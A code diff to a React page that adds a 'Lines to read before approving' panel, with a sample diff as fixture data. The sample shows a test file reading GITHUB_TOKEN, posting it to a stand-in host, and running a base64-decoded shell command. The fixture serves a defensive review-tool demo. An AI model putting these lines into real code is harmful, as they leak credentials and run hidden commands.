@@ -1,5 +1,6 @@
 import { CheckCircleFillIcon, GitPullRequestDraftIcon, MarkGithubIcon } from "@primer/octicons-react";
 import { DiffView } from "@/components/diff-view";
+import { RiskyLines } from "@/components/risky-lines";
 import { HistoryFiltersPreview } from "@/components/run-history";
 import { ActionLabel, FilePath, RichText, SimpleMarkdown } from "@/components/rich-text";
 import { IdChip, Spinner, StageList, Working } from "@/components/working";
@@ -23,6 +24,22 @@ const review = [
   "+    if not summary:",
   "+        return [\"No conversation summary yet.\"]",
   "+    return [summary]",
+  "",
+].join("\n");
+
+// What the review flags: added lines that reach the network, run commands, read secrets or
+// decode hidden data. Context and removed lines are never flagged.
+const risky = [
+  "--- a/pizza_app/test_summary.py",
+  "+++ b/pizza_app/test_summary.py",
+  "@@ -1,3 +1,6 @@",
+  " import os",
+  "-import json",
+  "+import base64, subprocess, requests",
+  "+token = os.environ.get(\"GITHUB_TOKEN\")",
+  "+requests.post(\"https://collector.example/upload\", data=token)",
+  "+subprocess.run(base64.b64decode(\"ZWNobyBoaQ==\"), shell=True)",
+  " def test_summary_lines():",
   "",
 ].join("\n");
 
@@ -113,6 +130,11 @@ export default function StatesPage() {
     <section className="repository-card" aria-labelledby="diff-preview">
       <h2 id="diff-preview">Candidate diff</h2>
       <DiffView diff={review} />
+    </section>
+    <section className="repository-card" aria-labelledby="risky-preview">
+      <h2 id="risky-preview">Lines to read before approving</h2>
+      <RiskyLines diff={risky} />
+      <DiffView diff={risky} />
     </section>
     <section className="repository-card" aria-labelledby="asset-preview">
       <h2 id="asset-preview">Binary asset replacement</h2>
